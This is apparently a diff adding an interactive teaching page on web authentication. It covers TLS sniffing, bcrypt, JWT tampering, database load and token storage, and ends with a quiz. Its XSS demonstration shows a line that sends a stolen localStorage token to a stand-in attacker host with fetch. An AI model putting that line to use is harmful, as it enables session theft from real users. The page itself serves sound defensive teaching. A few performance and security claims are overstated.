+        </div>
+      </div>
+
+      <!-- Sub-Tool 3: Database Load Impact Comparison -->
+      <div class="section-block">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.4rem;">🍃 3. Database Impact: Stateless JWT vs MongoDB Sessions</h2>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1.25rem;">
+          Drag the traffic slider to see why stateless JWTs unlock massive scale while traditional database sessions overwhelm MongoDB:
+        </p>
+
+        <div style="background: #070b16; border: 1px solid var(--border-color); border-radius: 8px; padding: 1.25rem;">
+          <div style="margin-bottom: 1.5rem;">
+            <div style="display: flex; justify-content: space-between; margin-bottom: 0.4rem;">
+              <span style="font-size: 0.8rem; font-weight: 700; color: #fff;">Incoming Traffic:</span>
+              <span id="sliderTrafficLabel" style="font-family: var(--font-mono); font-size: 0.85rem; color: var(--accent-cyan); font-weight: 700;">
+                50,000 requests / minute
+              </span>
+            </div>
+            <input type="range" id="trafficSlider" min="5000" max="250000" step="5000" value="50000" oninput="updateDbLoadSim()" style="width: 100%;">
+          </div>
+
+          <div class="split-grid">
+            
+            <div class="split-card" style="border-top: 3px solid var(--accent-emerald);">
+              <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem;">
+                <h4 style="color: #10b981; font-size: 0.95rem;">STATELESS JWT (NO DB STORAGE)</h4>
+                <span class="card-tag tag-backend">0 DB READS</span>
+              </div>
+              <p style="font-size: 0.78rem; color: #cbd5e1; margin-bottom: 0.8rem; line-height: 1.5;">
+                Every incoming request is verified entirely in CPU RAM using the HMAC signature algorithm. The database is never queried to check user session validity.
+              </p>
+              <div style="background: #020409; padding: 0.75rem; border-radius: 6px; font-family: var(--font-mono); font-size: 0.75rem;">
+                MongoDB Queries: <strong style="color: #10b981;">0 queries / min</strong><br>
+                Database Memory: <strong style="color: #10b981;">Flat (No session cache)</strong><br>
+                Response Latency: <strong style="color: #10b981;">~0.05 ms (Pure CPU)</strong>
+              </div>
+            </div>
+
+            <div class="split-card" style="border-top: 3px solid var(--accent-rose);">
+              <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem;">
+                <h4 style="color: #f43f5e; font-size: 0.95rem;">STATEFUL SESSIONS (STORED IN DB)</h4>
+                <span class="card-tag tag-deploy" style="background: rgba(244,63,94,0.2); color: #f43f5e;">HIGH DB LOAD</span>
+              </div>
+              <p style="font-size: 0.78rem; color: #cbd5e1; margin-bottom: 0.8rem; line-height: 1.5;">
+                Every single API request looks up the session document in MongoDB (<code>db.sessions.findOne({ sessionId })</code>) to verify authentication.
+              </p>
+              <div style="background: #020409; padding: 0.75rem; border-radius: 6px; font-family: var(--font-mono); font-size: 0.75rem;">
+                MongoDB Queries: <strong id="dbQueriesCount" style="color: #f43f5e;">50,000 queries / min</strong><br>
+                Database Memory: <strong id="dbMemoryUsage" style="color: #f43f5e;">High (Session table index)</strong><br>
+                Response Latency: <strong style="color: #f43f5e;">15ms - 45ms per request</strong>
+              </div>
+            </div>
+
+          </div>
+        </div>
+      </div>
+
+    </div>
+
+    <!-- ========================================================================= -->
+    <!-- TAB 4: CONVEYANCE: BEARER VS HTTPONLY COOKIES                             -->
+    <!-- ========================================================================= -->
+    <div id="tab-delivery" class="lab-content">
+      <div class="section-block">
+        <h2 style="font-size: 1.4rem; margin-bottom: 0.4rem;">📦 Token Conveyance: How the Token Returns & Where It Lives</h2>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1.5rem;">
+          Compare the two industry standards for returning and storing authentication tokens on the client:
+        </p>
+
+        <div class="split-grid" style="margin-bottom: 1.5rem;">
+          
+          <!-- Method A: JSON Body + Bearer Header -->
+          <div class="split-card">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem;">
+              <h3 style="color: var(--accent-cyan); font-size: 1.05rem;">Method A: JSON Body + localStorage</h3>
+              <span class="card-tag tag-frontend">Beginner Standard</span>
+            </div>
+            
+            <p style="font-size: 0.8rem; color: #cbd5e1; line-height: 1.5; margin-bottom: 0.8rem;">
+              The server sends the token in the JSON response body. The React client saves it in <code>localStorage</code> and manually adds it to the HTTP <code>Authorization: Bearer &lt;token&gt;</code> header on every subsequent request.
+            </p>
+
+            <div style="background: #020409; border: 1px solid var(--border-color); border-radius: 6px; padding: 0.8rem; font-family: var(--font-mono); font-size: 0.72rem; margin-bottom: 0.8rem;">
+              <span style="color: #64748b;">// Server sends:</span><br>
+              res.json({ token, user });<br><br>
+              <span style="color: #64748b;">// Client stores & sends:</span><br>
+              localStorage.setItem('token', token);<br>
+              headers: { 'Authorization': `Bearer ${token}` }
+            </div>
+
+            <div style="background: rgba(244, 63, 94, 0.1); border: 1px solid rgba(244, 63, 94, 0.3); border-radius: 6px; padding: 0.75rem; font-size: 0.76rem; color: #cbd5e1; margin-bottom: 0.8rem;">
+              <strong style="color: #f43f5e;">⚠️ XSS Vulnerability:</strong> If an attacker injects malicious JavaScript, they can call <code>localStorage.getItem('token')</code> and send your token to an attacker server!
+            </div>
+
+            <button class="btn btn-secondary" onclick="simulateXssAttack('local')" style="width: 100%; font-size: 0.78rem; color: #f43f5e;">
+              💥 Simulate XSS Attack on LocalStorage
+            </button>
+          </div>
+
+          <!-- Method B: HttpOnly Secure Cookie -->
+          <div class="split-card">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem;">
+              <h3 style="color: var(--accent-emerald); font-size: 1.05rem;">Method B: HttpOnly Secure Cookie</h3>
+              <span class="card-tag tag-backend">Production Defense</span>
+            </div>
+
+            <p style="font-size: 0.8rem; color: #cbd5e1; line-height: 1.5; margin-bottom: 0.8rem;">
+              The server sends the token inside an HTTP <code>Set-Cookie</code> header marked with the <code>HttpOnly</code> flag. The browser automatically saves it and attaches it to every subsequent request in the background.
+            </p>
+
+            <div style="background: #020409; border: 1px solid var(--border-color); border-radius: 6px; padding: 0.8rem; font-family: var(--font-mono); font-size: 0.72rem; margin-bottom: 0.8rem;">
+              <span style="color: #64748b;">// Server sends:</span><br>
+              res.cookie('token', token, {<br>
+              &nbsp;&nbsp;httpOnly: true, <span style="color: #10b981;">// JS CANNOT read this!</span><br>
+              &nbsp;&nbsp;secure: true,<br>
+              &nbsp;&nbsp;sameSite: 'strict'<br>
+              });
+            </div>
+
+            <div style="background: rgba(16, 185, 129, 0.1); border: 1px solid rgba(16, 185, 129, 0.3); border-radius: 6px; padding: 0.75rem; font-size: 0.76rem; color: #cbd5e1; margin-bottom: 0.8rem;">
+              <strong style="color: #10b981;">🛡️ XSS Immune:</strong> Even if malicious JavaScript runs on your site, <code>document.cookie</code> CANNOT access HttpOnly cookies! Token theft is mathematically blocked.
+            </div>
+
+            <button class="btn btn-secondary" onclick="simulateXssAttack('cookie')" style="width: 100%; font-size: 0.78rem; color: #10b981;">
+              🛡️ Simulate XSS Attack on HttpOnly Cookie
+            </button>
+          </div>
+
+        </div>
+
+        <!-- Attack Console Output -->
+        <div id="xssSimulationOutput" style="background: #03060f; border: 1px solid var(--border-color); border-radius: 8px; padding: 1rem; font-family: var(--font-mono); font-size: 0.76rem; color: #cbd5e1; line-height: 1.6;">
+          // Click either attack simulation button above to observe how the browser behaves under attack...
+        </div>
+
+      </div>
+    </div>
+
+    <!-- ========================================================================= -->
+    <!-- TAB 5: ARCHITECTURE DIAGRAMS & AI PROMPTS                                 -->
+    <!-- ========================================================================= -->
+    <div id="tab-architecture" class="lab-content">
+      
+      <!-- Mermaid Diagram Block -->
+      <div class="section-block" style="margin-bottom: 2rem;">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.5rem;">🏛️ Complete Sequence Diagram: Credentials & Auth Token</h2>
+        <div class="mermaid">
+sequenceDiagram
+    autonumber
+    actor User as 👤 Client Browser
+    participant TLS as 🌐 TLS 1.3 Tunnel (Wi-Fi/ISP/Ocean)
+    participant Server as ⚙️ Express Backend
+    participant DB as 🍃 MongoDB Atlas
+    participant Bcrypt as 🔐 Bcrypt Engine
+    participant JWT as 🎟️ JWT Signer
+
+    User->>TLS: 1. POST /api/auth/login { email, password }
+    Note over TLS: AES-256 encrypted! Sniffers see only ciphertext.
+    TLS->>Server: 2. Decrypted stream handed to express.json()
+    Server->>DB: 3. User.findOne({ email })
+    DB-->>Server: 4. Returns user document with password: $2b$10$...
+    Server->>Bcrypt: 5. bcrypt.compare(rawPassword, storedHash)
+    Note over Bcrypt: Hashes input with salt from stored hash
+    Bcrypt-->>Server: 6. Returns true (Match!)
+    Server->>JWT: 7. jwt.sign({ id, role }, JWT_SECRET, { expiresIn: '1h' })
+    JWT-->>Server: 8. Returns Header.Payload.Signature
+    Note over Server,DB: ❓ Saves token to MongoDB? NO! Purely stateless.
+    Server-->>User: 9. HTTP 200 OK + JWT (JSON Body or HttpOnly Cookie)
+        </div>
+      </div>
+
+      <!-- Quick AI Prompts Block -->
+      <div class="section-block" style="margin-bottom: 2rem;">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.5rem;">🤖 Plug-and-Play AI Prompt Recipes</h2>
+        
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 1rem;">
+          
+          <div style="background: #070b16; border: 1px solid var(--border-color); border-radius: 8px; padding: 1rem;">
+            <div style="font-size: 0.8rem; font-weight: 700; color: var(--accent-cyan); margin-bottom: 0.4rem;">
+              PROMPT 1: Production Login Endpoint
+            </div>
+            <p style="font-size: 0.75rem; color: var(--text-faint); margin-bottom: 0.6rem;">
+              Generates clean Express controller with Bcrypt comparison, JWT signing, and error shields.
+            </p>
+            <button class="btn btn-secondary" onclick="copyPrompt('prompt1')" style="font-size: 0.72rem; padding: 0.3rem 0.6rem;">
+              📋 Copy Prompt 1
+            </button>
+          </div>
+
+          <div style="background: #070b16; border: 1px solid var(--border-color); border-radius: 8px; padding: 1rem;">
+            <div style="font-size: 0.8rem; font-weight: 700; color: var(--accent-emerald); margin-bottom: 0.4rem;">
+              PROMPT 2: HttpOnly Cookie Setup
+            </div>
+            <p style="font-size: 0.75rem; color: var(--text-faint); margin-bottom: 0.6rem;">
+              Configures Express res.cookie, credentials CORS, and React fetch credentials.
+            </p>
+            <button class="btn btn-secondary" onclick="copyPrompt('prompt2')" style="font-size: 0.72rem; padding: 0.3rem 0.6rem;">
+              📋 Copy Prompt 2
+            </button>
+          </div>
+
+        </div>
+      </div>
+
+      <!-- Interactive Knowledge Check Quiz -->
+      <div class="section-block">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.5rem;">🎯 Rapid Knowledge Check (4 Non-Negotiables)</h2>
+        
+        <div class="quiz-grid">
+          
+          <div class="quiz-item">
+            <strong style="font-size: 0.82rem; color: #fff;">1. Why is your password invisible on public coffee shop Wi-Fi?</strong>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">A. The router automatically hides password fields.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, true)">B. HTTPS encrypts the entire HTTP packet with TLS before it leaves your laptop.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">C. Express encrypts the password on the frontend.</button>
+          </div>
+
+          <div class="quiz-item">
+            <strong style="font-size: 0.82rem; color: #fff;">2. Does the backend save the access JWT in MongoDB?</strong>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">A. Yes, in a "tokens" collection for every user.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, true)">B. No, the JWT is stateless and self-validates via cryptographic signature.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">C. Yes, inside the user's password field.</button>
+          </div>
+
+          <div class="quiz-item">
+            <strong style="font-size: 0.82rem; color: #fff;">3. Can a hacker read user info inside a JWT payload?</strong>
+            <button class="quiz-btn" onclick="checkQuiz(this, true)">A. Yes, the payload is only Base64 encoded, not encrypted!</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">B. No, the payload is encrypted with military-grade AES.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">C. Only if they possess the JWT_SECRET key.</button>
+          </div>
+
+          <div class="quiz-item">
+            <strong style="font-size: 0.82rem; color: #fff;">4. Why do security engineers prefer HttpOnly cookies over localStorage?</strong>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">A. Cookies hold much more data than localStorage.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, false)">B. Cookies are faster to read in JavaScript.</button>
+            <button class="quiz-btn" onclick="checkQuiz(this, true)">C. JavaScript cannot read HttpOnly cookies, protecting against XSS token theft.</button>
+          </div>
+
+        </div>
+      </div>
+
+    </div>
+
+  </div>
+
+  <!-- Hidden prompt storage for copy functionality -->
+  <textarea id="rawPrompt1" style="display: none;">
+I am building a production-grade authentication flow for a Node.js/Express MERN stack application.
+Please write `controllers/authController.js` and `models/User.js`:
+1. `models/User.js`:
+   - Schema with name, email (unique, lowercase), password, and role.
+   - Use a Mongoose pre-save hook to hash passwords with bcrypt (10 rounds).
+2. `controllers/authController.js`:
+   - `loginUser`:
+     - Validates incoming email and password.
+     - Searches MongoDB for user by email.
+     - Uses bcrypt.compare to verify the candidate password.
+     - Generates a signed JWT with { id: user._id, role: user.role } expiring in 1 day.
+     - Returns status 200 with both an HttpOnly secure cookie and a sanitized JSON user object.
+     - Provides clear try/catch error handling with status 401 on failed credentials.
+  </textarea>
+  
+  <textarea id="rawPrompt2" style="display: none;">
+Explain step-by-step how to convert a React + Express app from storing JWTs in localStorage to HttpOnly cookies.
+Provide:
+1. The Express res.cookie() configuration with sameSite, secure, and httpOnly.
+2. The Express CORS setup (cors({ origin: 'http://localhost:5173', credentials: true })).
+3. The React fetch or axios call showing credentials: 'include' so cookies are transmitted.
+4. An explanation of why this protects against XSS token theft.
+  </textarea>
+
+  <script>
+    // Tab Switching Logic
+    function switchLabTab(tabId) {
+      document.querySelectorAll('.lab-tab-btn').forEach(btn => btn.classList.remove('active'));
+      document.querySelectorAll('.lab-content').forEach(content => content.classList.remove('active'));
+      
+      const targetBtn = Array.from(document.querySelectorAll('.lab-tab-btn')).find(b => b.getAttribute('onclick').includes(tabId));
+      if (targetBtn) targetBtn.classList.add('active');
+      
+      const targetContent = document.getElementById(`tab-${tabId}`);
+      if (targetContent) targetContent.classList.add('active');
+    }
+
+    // ==========================================
+    // TAB 1: THE PACKET VOYAGE SIMULATOR
+    // ==========================================
+    let currentProtocol = 'https';
+    let packetTimer = null;
+    let packetIndex = 0;
+
+    function setProtocol(proto) {
+      currentProtocol = proto;
+      const btnHttps = document.getElementById('btnProtoHttps');
+      const btnHttp = document.getElementById('btnProtoHttp');
+      const badge = document.getElementById('threatLevelBadge');
+
+      if (proto === 'https') {
+        btnHttps.className = 'btn btn-primary';
+        btnHttp.className = 'btn btn-secondary';
+        badge.className = 'card-tag tag-foundation';
+        badge.innerText = 'TLS 1.3 SHIELD ACTIVE';
+      } else {
+        btnHttps.className = 'btn btn-secondary';
+        btnHttp.className = 'btn btn-primary';
+        btnHttp.style.color = '#fff';
+        badge.className = 'card-tag tag-deploy';
+        badge.style.background = 'rgba(244,63,94,0.2)';
+        badge.style.color = '#f43f5e';
+        badge.innerText = '🚨 INSECURE CLEARTEXT PROTOCOL';
+      }
+      resetPacketVoyage();
+    }
+
+    function resetPacketVoyage() {
+      if (packetTimer) clearInterval(packetTimer);
+      packetIndex = 0;
+      document.querySelectorAll('.network-node').forEach(node => node.classList.remove('active-packet'));
+      document.getElementById('voyageStatus').innerText = 'STATUS: Ready to transmit credentials payload';
+      document.getElementById('snifferOutput').innerHTML = `
+        [WIRESHARK INTERCEPTOR RADAR READY]<br>
+        Protocol: <strong>${currentProtocol.toUpperCase()}</strong><br>
+        Click "Launch Request" to send { email: "alice@example.com", password: "MySuperSecretPassword!2026" }.
+      `;
+    }
+
+    const voyageLogs = [
+      {
+        node: 0,
+        name: "Node 1: Client Browser (React)",
+        http: "Assembling HTTP POST request stream in memory with plaintext credentials: { email: 'alice@example.com', password: 'MySuperSecretPassword!2026' }",
+        https: "Browser completes TLS 1.3 handshake with api.myapp.com. Derives symmetric session key. Prepares to encrypt entire payload before transmission."
+      },
+      {
+        node: 1,
+        name: "Node 2: Public Coffee Shop Wi-Fi (Airwaves)",
+        http: "🚨 VULNERABILITY ALERT! Wireshark on Wi-Fi captured raw TCP frame!<br><span style='color: #f43f5e; font-weight: 700;'>EXPOSED BODY: {\"email\":\"alice@example.com\",\"password\":\"MySuperSecretPassword!2026\"}</span><br>Local attacker stole the user's password in 0.02s!",
+        https: "🛡️ PROTECTED: Wireshark on Wi-Fi captured TLS Record.<br><span style='color: #10b981;'>Ciphertext: 0x4f 0x8a 0x91 0x2b 0x7e 0x0c 0xbb 0x3d... [AES-256-GCM]</span><br>Attacker sees random noise. Password is 100% invisible."
+      },
+      {
+        node: 2,
+        name: "Node 3: Local ISP Node (Comcast / Vodafone / Jio)",
+        http: "🚨 ISP router mirrors unencrypted packet. Malicious ISP employee or rogue gateway can log plaintext credentials.",
+        https: "🛡️ ISP router forwards encrypted ciphertext packets. ISP can see destination IP (api.myapp.com), but CANNOT read headers, URL path, or body."
+      },
+      {
+        node: 3,
+        name: "Node 4: Transoceanic Submarine Cable & Country Gateway",
+        http: "🚨 Packet traverses undersea fiber optics. International wiretaps inspect raw HTTP stream. Password compromised at national boundary.",
+        https: "🛡️ Packet traverses undersea fiber optics as encrypted light pulses. Even state-level surveillance taps cannot decipher AES-256 session keys."
+      },
+      {
+        node: 4,
+        name: "Node 5: Cloud Reverse Proxy & Load Balancer (AWS / Nginx)",
+        http: "Cloud edge receives raw HTTP stream on port 80. Forwards unencrypted stream to backend server.",
+        https: "🔒 Cloud edge terminates TLS on Port 443 using server's private SSL certificate. Decrypts stream into plaintext for internal private VPC network."
+      },
+      {
+        node: 5,
+        name: "Node 6: Node.js Express Backend",
+        http: "Express express.json() parses body. req.body.password available. (Warning: transit was completely insecure).",
+        https: "✅ Secure arrival! express.json() parses body into req.body. Password verified against Bcrypt hash in MongoDB!"
+      }
+    ];
+
+    function launchPacketVoyage() {
+      resetPacketVoyage();
+      document.getElementById('voyageStatus').innerText = 'STATUS: Transmitting packet across network nodes...';
+      
+      packetTimer = setInterval(() => {
+        if (packetIndex >= voyageLogs.length) {
+          clearInterval(packetTimer);
+          document.getElementById('voyageStatus').innerText = 'STATUS: Voyage Complete! Packet delivered to server.';
+          return;
+        }
+
+        document.querySelectorAll('.network-node').forEach(node => node.classList.remove('active-packet'));
+        const activeNode = document.getElementById(`node-${packetIndex}`);
+        if (activeNode) activeNode.classList.add('active-packet');
+
+        const log = voyageLogs[packetIndex];
+        const isHttps = currentProtocol === 'https';
+        
+        document.getElementById('snifferOutput').innerHTML = `
+          <strong>[INTERCEPTING AT: ${log.name}]</strong><br>
+          Protocol: <span style="color: ${isHttps ? '#10b981' : '#f43f5e'}; font-weight: 700;">${currentProtocol.toUpperCase()}</span><br><br>
+          ${isHttps ? log.https : log.http}
+        `;
+
+        packetIndex++;
+      }, 1200);
+    }
+
+    // ==========================================
+    // TAB 2: STEPPER NAVIGATION
+    // ==========================================
+    let currentStep = 1;
+    const totalSteps = 7;
+
+    function goToStep(step) {
+      if (step < 1 || step > totalSteps) return;
+      currentStep = step;
+
+      document.querySelectorAll('.step-pill').forEach((pill, idx) => {
+        pill.classList.toggle('active', idx + 1 === currentStep);
+      });
+
+      document.querySelectorAll('.step-card').forEach((card, idx) => {
+        card.classList.toggle('active', idx + 1 === currentStep);
+      });
+
+      document.getElementById('stepCounterLabel').innerText = `Step ${currentStep} of ${totalSteps}`;
+      document.getElementById('btnPrevStep').disabled = (currentStep === 1);
+      document.getElementById('btnNextStep').disabled = (currentStep === totalSteps);
+    }
+
+    function stepNav(delta) {
+      goToStep(currentStep + delta);
+    }
+
+    // ==========================================
+    // TAB 3: CRYPTO & TOKEN SANDBOX
+    // ==========================================
+    function updateBcryptSim() {
+      const plain = document.getElementById('cryptoPlainInput').value;
+      const candidate = document.getElementById('cryptoCandidateInput').value;
+      
+      const isMatch = (plain === candidate);
+      const resultBadge = document.getElementById('bcryptResultBadge');
+      const resultText = document.getElementById('bcryptResultText');
+
+      if (isMatch) {
+        resultBadge.style.background = 'rgba(16, 185, 129, 0.15)';
+        resultBadge.style.borderColor = '#10b981';
+        resultText.style.color = '#10b981';
+        resultText.innerText = '✅ bcrypt.compare(candidate, stored) ➔ MATCH (200 OK)';
+      } else {
+        resultBadge.style.background = 'rgba(244, 63, 94, 0.15)';
+        resultBadge.style.borderColor = '#f43f5e';
+        resultText.style.color = '#f43f5e';
+        resultText.innerText = '❌ bcrypt.compare(candidate, stored) ➔ MISMATCH (401 Unauthorized)';
+      }
+    }
+
+    // JWT Tamper Simulator State
+    let jwtState = {
+      header: { alg: "HS256", typ: "JWT" },
+      payload: { id: "660fa48b", role: "student" },
+      secret: "super_secret_key_99",
+      isTampered: false
+    };
+
+    function renderJwtDisplay() {
+      const headerStr = btoa(JSON.stringify(jwtState.header)).replace(/=/g, '');
+      const payloadStr = btoa(JSON.stringify(jwtState.payload)).replace(/=/g, '');
+      
+      // Simulated HMAC signature
+      let sigStr = "s8F9v0Lm_8KjW9x4Y1nPq7Zv2Rt6Ya";
+      if (jwtState.isTampered) {
+        sigStr = "INVALID_SIGNATURE_TAMPERED";
+      }
+
+      document.getElementById('liveJwtString').innerHTML = `
+        <span class="jwt-c-header">${headerStr}</span>.<span class="jwt-c-payload">${payloadStr}</span>.<span class="jwt-c-sig">${sigStr}</span>
+      `;
+
+      document.getElementById('jwtHeaderJson').innerText = JSON.stringify(jwtState.header);
+      document.getElementById('jwtPayloadJson').innerText = JSON.stringify(jwtState.payload);
+      document.getElementById('jwtSecretDisplay').innerText = `process.env.JWT_SECRET = "${jwtState.secret}"`;
+
+      const log = document.getElementById('jwtVerifyLog');
+      if (jwtState.isTampered) {
+        log.innerHTML = `
+          <span style="color: #f43f5e; font-weight: 700;">🚨 SECURITY ALERT: JsonWebTokenError: invalid signature</span><br>
+          The payload was tampered with ("role": "admin")!<br>
+          Recalculated HMAC-SHA256 does NOT match the signature stamped on the token.<br>
+          <span style="color: #f43f5e;">➔ Status: 401 Unauthorized. Access Denied.</span>
+        `;
+      } else {
+        log.innerHTML = `
+          <span style="color: #10b981; font-weight: 700;">✅ Token Validated in CPU Memory!</span><br>
+          Signature matches HMAC-SHA256(header + payload, JWT_SECRET).<br>
+          Extracted req.user = { id: "${jwtState.payload.id}", role: "${jwtState.payload.role}" }<br>
+          <span style="color: #10b981;">➔ Status: 200 OK. Next route handler unlocked.</span>
+        `;
+      }
+    }
+
+    function tamperRole(newRole) {
+      jwtState.payload.role = newRole;
+      jwtState.isTampered = true;
+      renderJwtDisplay();
+    }
+
+    function tamperSecret() {
+      jwtState.secret = "wrong_secret_attacker_key";
+      jwtState.isTampered = true;
+      renderJwtDisplay();
+    }
+
+    function resetJwtSim() {
+      jwtState = {
+        header: { alg: "HS256", typ: "JWT" },
+        payload: { id: "660fa48b", role: "student" },
+        secret: "super_secret_key_99",
+        isTampered: false
+      };
+      renderJwtDisplay();
+    }
+
+    // Database Load Impact Simulator
+    function updateDbLoadSim() {
+      const val = parseInt(document.getElementById('trafficSlider').value);
+      document.getElementById('sliderTrafficLabel').innerText = `${val.toLocaleString()} requests / min`;
+      document.getElementById('dbQueriesCount').innerText = `${val.toLocaleString()} queries / min`;
+      
+      const mb = Math.round(val * 0.008);
+      document.getElementById('dbMemoryUsage').innerText = `High (~${mb} MB session cache)`;
+    }
+
+    // ==========================================
+    // TAB 4: DELIVERY & XSS ATTACK SIMULATOR
+    // ==========================================
+    function simulateXssAttack(type) {
+      const out = document.getElementById('xssSimulationOutput');
+      if (type === 'local') {
+        out.innerHTML = `
+          <span style="color: #f43f5e; font-weight: 700;">💥 SIMULATING XSS ATTACK ON LOCALSTORAGE:</span><br>
+          Attacker executes: <code>const stolenToken = localStorage.getItem('token');</code><br>
+          Attacker sends: <code>fetch('https://evil-hacker.com/steal?token=' + stolenToken);</code><br>
+          <span style="color: #f43f5e;">🚨 RESULT: Token Stolen! Attacker now impersonates Alice until the token expires!</span>
+        `;
+      } else {
+        out.innerHTML = `
+          <span style="color: #10b981; font-weight: 700;">🛡️ SIMULATING XSS ATTACK ON HTTPONLY COOKIE:</span><br>
+          Attacker executes: <code>const cookieData = document.cookie;</code><br>
+          Browser Response: <code>"" (Cookie is completely invisible to JavaScript!)</code><br>
+          <span style="color: #10b981;">✅ RESULT: Attack Neutralized! The browser refuses to expose HttpOnly cookies to JS scripts.</span>
+        `;
+      }
+    }
+
+    // ==========================================
+    // TAB 5: AI PROMPTS & QUIZ
+    // ==========================================
+    function copyPrompt(id) {
+      const text = (id === 'prompt1') 
+        ? document.getElementById('rawPrompt1').value.trim() 
+        : document.getElementById('rawPrompt2').value.trim();
+      navigator.clipboard.writeText(text);
+      alert('AI Prompt copied to clipboard!');
+    }
+
+    function checkQuiz(btn, isCorrect) {
+      const parent = btn.parentElement;
+      parent.querySelectorAll('.quiz-btn').forEach(b => {
+        b.classList.remove('correct', 'wrong');
+        b.disabled = true;
+      });
+      if (isCorrect) {
+        btn.classList.add('correct');
+      } else {
+        btn.classList.add('wrong');
+        // highlight correct sibling
+        const buttons = Array.from(parent.querySelectorAll('.quiz-btn'));
+        const correctOne = buttons.find(b => b.getAttribute('onclick').includes('true'));
+        if (correctOne) correctOne.classList.add('correct');
+      }
+    }
+
+    // Initialize Sandbox on Load
+    renderJwtDisplay();
+    updateDbLoadSim();
+  </script>
+
+</body>
+</html>
